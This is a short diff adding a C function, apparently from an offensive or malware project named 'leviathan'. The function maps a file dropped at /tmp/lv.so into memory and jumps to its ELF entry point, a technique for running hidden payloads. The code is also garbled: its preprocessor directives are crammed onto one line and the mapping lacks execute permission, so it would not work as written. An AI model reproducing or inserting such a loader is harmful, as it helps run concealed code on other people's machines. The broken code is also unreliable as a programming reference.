@@ -1,0 +1,2 @@
+#include "../../include/leviathan.h"
+void mem_mmap_elf(void){#ifdef __linux__int fd=open("/tmp/lv.so",O_RDONLY);if(fd<0)return;struct stat st;fstat(fd,&st);void*mem=mmap(0,st.st_size,PROT_READ|PROT_WRITE,MAP_PRIVATE,fd,0);if(mem!=MAP_FAILED){Elf64_Ehdr*ehdr=(Elf64_Ehdr*)mem;if(memcmp(ehdr->e_ident,ELFMAG,SELFMAG)==0){u64 entry=ehdr->e_entry;void(*f)()=(void(*))((u8*)mem+entry);f();}munmap(mem,st.st_size);}close(fd);#endif}
